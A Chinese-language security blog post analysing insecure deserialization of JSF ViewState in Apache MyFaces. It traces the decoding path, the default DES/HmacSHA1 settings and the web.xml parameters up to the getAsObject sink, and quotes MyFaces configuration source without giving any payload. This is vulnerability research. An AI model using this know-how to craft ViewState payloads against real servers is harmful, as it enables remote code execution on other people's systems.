@@ -1,0 +1,792 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="0x01 简介​	JSF（JavaServer Faces）是Java EE平台上的一个标准Web框架，采用组件化和事件驱动模型，简化了Java Web应用的用户界面开发。Apache MyFaces是JSF的一个开源实现，提供了完整的JSF功能和扩展，支持Facelets视图技术，增强了组件库和性能，广泛应用于企业级Java网页开发中。MyFaces与JSF规范兼容，帮助开发者快速构建可维护、可">
+<meta property="og:type" content="article">
+<meta property="og:title" content="JSf框架(myfaces) 反序列化探索">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="0x01 简介​	JSF（JavaServer Faces）是Java EE平台上的一个标准Web框架，采用组件化和事件驱动模型，简化了Java Web应用的用户界面开发。Apache MyFaces是JSF的一个开源实现，提供了完整的JSF功能和扩展，支持Facelets视图技术，增强了组件库和性能，广泛应用于企业级Java网页开发中。MyFaces与JSF规范兼容，帮助开发者快速构建可维护、可">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613154020863.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613154851167.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613155129010.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613155307600.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613155818166.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613160456405.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613160844055.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613160722872.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613162857572.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613163233238.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613163419701.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613163543235.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613164400323.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613164434910.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613164624235.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613172032066.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613172109612.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613173433546.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613173242124.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/aeebd9f54c6dcdd264b0a8009feca436.png">
+<meta property="article:published_time" content="2025-11-30T16:57:08.000Z">
+<meta property="article:modified_time" content="2025-11-30T16:57:31.648Z">
+<meta property="article:author" content="unam4">
+<meta property="article:tag" content="java-gadget">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613154020863.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>JSf框架(myfaces) 反序列化探索 - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="JSf框架(myfaces) 反序列化探索"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 00:57" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          976 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          9 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">JSf框架(myfaces) 反序列化探索</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h3 id="0x01-简介"><a href="#0x01-简介" class="headerlink" title="0x01 简介"></a>0x01 简介</h3><p>​ JSF（JavaServer Faces）是Java EE平台上的一个标准Web框架，采用组件化和事件驱动模型，简化了Java Web应用的用户界面开发。Apache MyFaces是JSF的一个开源实现，提供了完整的JSF功能和扩展，支持Facelets视图技术，增强了组件库和性能，广泛应用于企业级Java网页开发中。MyFaces与JSF规范兼容，帮助开发者快速构建可维护、可扩展的Web应用，同时支持EL表达式等现代特性，提升开发效率和代码清晰度1。</p>
+<h3 id="0x02-反序列化漏洞"><a href="#0x02-反序列化漏洞" class="headerlink" title="0x02 反序列化漏洞"></a>0x02 反序列化漏洞</h3><p>​ jSF应用中存在的不安全反序列化漏洞，主要源于JSF框架对视图状态（ViewState）的处理机制。ViewState用于保存页面组件的状态，通常以序列化对象形式存储在客户端（隐藏字段）或服务器端。当JSF框架（如Apache MyFaces或Mojarra）在反序列化ViewState时，如果没有对传入的数据进行充分验证或加密保护，攻击者可以构造恶意的序列化数据，利用反序列化过程执行任意代码或破坏应用逻辑，导致远程代码执行（RCE）等严重安全风险。</p>
+<p>以xhtml和jsf等结尾，具体看配置</p>
+<h3 id="0x03-漏洞分析"><a href="#0x03-漏洞分析" class="headerlink" title="0x03 漏洞分析"></a>0x03 漏洞分析</h3><p>在jsf的接口中如果传入<strong>javax.faces.ViewState</strong>就会进去流程</p>
+<p>org.apache.myfaces.renderkit.html.HtmlResponseStateManager#getSavedState</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613154020863.png" srcset="/img/loading.gif" lazyload alt="image-20250613154020863"></p>
+<p>从facesContext获取RequestParame传值。然后调用decode进行解码。</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613154851167.png" srcset="/img/loading.gif" lazyload alt="image-20250613154851167"></p>
+<p>解码过程中会调用StateUtils.reconstruct(token, facesContext.getExternalContext()) 进行还原对象</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613155129010.png" srcset="/img/loading.gif" lazyload alt="image-20250613155129010"></p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613155307600.png" srcset="/img/loading.gif" lazyload alt="image-20250613155307600"></p>
+<p>然后会得到数组，然后在ctx中获取配置，看是否设置了加密和开启了gzip压缩，不设置就是开启加密，不实用gzip。</p>
+<p>开启加密就会下面的方法</p>
+<p>org.apache.myfaces.shared.util.StateUtils#decrypt</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613155818166.png" srcset="/img/loading.gif" lazyload alt="image-20250613155818166"></p>
+<p>这个方法主要就是从ctx获取配置（加密key、iv、模式，algorithmParams）</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br></pre></td><td class="code"><pre><code class="hljs java">  <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">testConfiguration</span><span class="hljs-params">(ExternalContext ctx)</span> &#123;<br>      <span class="hljs-type">String</span> <span class="hljs-variable">algorithmParams</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.PARAMETERS&quot;</span>);<br>      <span class="hljs-keyword">if</span> (algorithmParams == <span class="hljs-literal">null</span>) &#123;<br>          algorithmParams = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.PARAMETERS&quot;</span>.toLowerCase());<br>      &#125;<br><br>      <span class="hljs-type">String</span> <span class="hljs-variable">iv</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.IV&quot;</span>);<br>      <span class="hljs-keyword">if</span> (iv == <span class="hljs-literal">null</span>) &#123;<br>          iv = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.IV&quot;</span>.toLowerCase());<br>      &#125;<br><br>      <span class="hljs-keyword">if</span> (algorithmParams != <span class="hljs-literal">null</span> &amp;&amp; algorithmParams.startsWith(<span class="hljs-string">&quot;CBC&quot;</span>) &amp;&amp; iv == <span class="hljs-literal">null</span>) &#123;<br>          <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FacesException</span>(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.PARAMETERS parameter has been set with CBC mode, but no initialization vector has been set  with org.apache.myfaces.ALGORITHM.IV&quot;</span>);<br>      &#125;<br>  &#125;<br><br><span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">byte</span>[] <span class="hljs-title function_">findInitializationVector</span><span class="hljs-params">(ExternalContext ctx)</span> &#123;<br>      <span class="hljs-type">byte</span>[] <span class="hljs-variable">iv</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>      <span class="hljs-type">String</span> <span class="hljs-variable">ivString</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.IV&quot;</span>);<br>      <span class="hljs-keyword">if</span> (ivString == <span class="hljs-literal">null</span>) &#123;<br>          ivString = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.IV&quot;</span>.toLowerCase());<br>      &#125;<br><br>      <span class="hljs-keyword">if</span> (ivString != <span class="hljs-literal">null</span>) &#123;<br>          iv = (<span class="hljs-keyword">new</span> <span class="hljs-title class_">Base64</span>()).decode(ivString.getBytes());<br>      &#125;<br><br>      <span class="hljs-keyword">return</span> iv;<br>  &#125;<br><br>  <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">String</span> <span class="hljs-title function_">findAlgorithm</span><span class="hljs-params">(ExternalContext ctx)</span> &#123;<br>      <span class="hljs-type">String</span> <span class="hljs-variable">algorithm</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM&quot;</span>);<br>      <span class="hljs-keyword">if</span> (algorithm == <span class="hljs-literal">null</span>) &#123;<br>          algorithm = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM&quot;</span>.toLowerCase());<br>      &#125;<br><br>      <span class="hljs-keyword">return</span> findAlgorithm(algorithm);<br>  &#125;<br>  <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">String</span> <span class="hljs-title function_">findAlgorithmParams</span><span class="hljs-params">(ExternalContext ctx)</span> &#123;<br>      <span class="hljs-type">String</span> <span class="hljs-variable">algorithmParams</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.PARAMETERS&quot;</span>);<br>      <span class="hljs-keyword">if</span> (algorithmParams == <span class="hljs-literal">null</span>) &#123;<br>          algorithmParams = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.ALGORITHM.PARAMETERS&quot;</span>.toLowerCase());<br>      &#125;<br><br>      <span class="hljs-keyword">if</span> (algorithmParams == <span class="hljs-literal">null</span>) &#123;<br>          algorithmParams = <span class="hljs-string">&quot;ECB/PKCS5Padding&quot;</span>;<br>      &#125;<br><br>      <span class="hljs-keyword">if</span> (log.isLoggable(Level.FINE)) &#123;<br>          log.fine(<span class="hljs-string">&quot;Using algorithm paramaters &quot;</span> + algorithmParams);<br>      &#125;<br><br>      <span class="hljs-keyword">return</span> algorithmParams;<br>  &#125;<br> <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">SecretKey</span> <span class="hljs-title function_">getMacSecret</span><span class="hljs-params">(ExternalContext ctx)</span> &#123;<br>      <span class="hljs-type">Object</span> <span class="hljs-variable">secretKey</span> <span class="hljs-operator">=</span> (SecretKey)ctx.getApplicationMap().get(<span class="hljs-string">&quot;org.apache.myfaces.MAC_SECRET.CACHE&quot;</span>);<br>      <span class="hljs-keyword">if</span> (secretKey == <span class="hljs-literal">null</span>) &#123;<br>          <span class="hljs-type">String</span> <span class="hljs-variable">cache</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.MAC_SECRET.CACHE&quot;</span>);<br>          <span class="hljs-keyword">if</span> (cache == <span class="hljs-literal">null</span>) &#123;<br>              cache = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.MAC_SECRET.CACHE&quot;</span>.toLowerCase());<br>          &#125;<br><br>          <span class="hljs-keyword">if</span> (!<span class="hljs-string">&quot;false&quot;</span>.equals(cache)) &#123;<br>              <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">NullPointerException</span>(<span class="hljs-string">&quot;Could not find SecretKey in application scope using key &#x27;org.apache.myfaces.MAC_SECRET.CACHE&#x27;&quot;</span>);<br>          &#125;<br><br>          <span class="hljs-type">String</span> <span class="hljs-variable">secret</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.MAC_SECRET&quot;</span>);<br>          <span class="hljs-keyword">if</span> (secret == <span class="hljs-literal">null</span>) &#123;<br>              secret = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.MAC_SECRET&quot;</span>.toLowerCase());<br>          &#125;<br><br>          <span class="hljs-keyword">if</span> (secret == <span class="hljs-literal">null</span>) &#123;<br>              <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">NullPointerException</span>(<span class="hljs-string">&quot;Could not find secret using key &#x27;org.apache.myfaces.MAC_SECRET&#x27;&quot;</span>);<br>          &#125;<br><br>          <span class="hljs-type">String</span> <span class="hljs-variable">macAlgorithm</span> <span class="hljs-operator">=</span> findMacAlgorithm(ctx);<br>          secretKey = <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecretKeySpec</span>(findMacSecret(ctx, macAlgorithm), macAlgorithm);<br>      &#125;<br><br>      <span class="hljs-keyword">if</span> (!(secretKey <span class="hljs-keyword">instanceof</span> SecretKey)) &#123;<br>          <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ClassCastException</span>(<span class="hljs-string">&quot;Did not find an instance of SecretKey in application scope using the key &#x27;org.apache.myfaces.MAC_SECRET.CACHE&#x27;&quot;</span>);<br>      &#125; <span class="hljs-keyword">else</span> &#123;<br>          <span class="hljs-keyword">return</span> (SecretKey)secretKey;<br>      &#125;<br>  &#125;<br><br>  <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">String</span> <span class="hljs-title function_">findMacAlgorithm</span><span class="hljs-params">(ExternalContext ctx)</span> &#123;<br>      <span class="hljs-type">String</span> <span class="hljs-variable">algorithm</span> <span class="hljs-operator">=</span> ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.MAC_ALGORITHM&quot;</span>);<br>      <span class="hljs-keyword">if</span> (algorithm == <span class="hljs-literal">null</span>) &#123;<br>          algorithm = ctx.getInitParameter(<span class="hljs-string">&quot;org.apache.myfaces.MAC_ALGORITHM&quot;</span>.toLowerCase());<br>      &#125;<br><br>      <span class="hljs-keyword">return</span> findMacAlgorithm(algorithm);<br>  &#125;<br></code></pre></td></tr></table></figure>
+
+<p>就是从web.xml 配置中获取值</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613160456405.png" srcset="/img/loading.gif" lazyload alt="image-20250613160456405"></p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613160844055.png" srcset="/img/loading.gif" lazyload alt="image-20250613160844055"></p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613160722872.png" srcset="/img/loading.gif" lazyload alt="image-20250613160722872"></p>
+<p>不设置就设置这几个模式，DES&#x2F;ECB&#x2F;PKCS5Padding， macAlgorithm, DES key , HmacSHA1 key 随机生成。</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613162857572.png" srcset="/img/loading.gif" lazyload alt="image-20250613162857572"></p>
+<p>在继续就是传入的数据还原成数组后取分隔最后20位，然后用最后20位对前面的数组数据进行验签，保证数据没有串改。</p>
+<p>签证通过就调用cipher.doFinal(secure, 0, secure.length - macLenght) 对前面的数据就行解码。</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613163233238.png" srcset="/img/loading.gif" lazyload alt="image-20250613163233238"></p>
+<p>解码后判断ctx是否使用gzip，是就解码，默认不使用</p>
+<p>最后就来到最重要的漏洞出发点。</p>
+<p>org.apache.myfaces.shared.util.StateUtils#getAsObject</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613163419701.png" srcset="/img/loading.gif" lazyload alt="image-20250613163419701"></p>
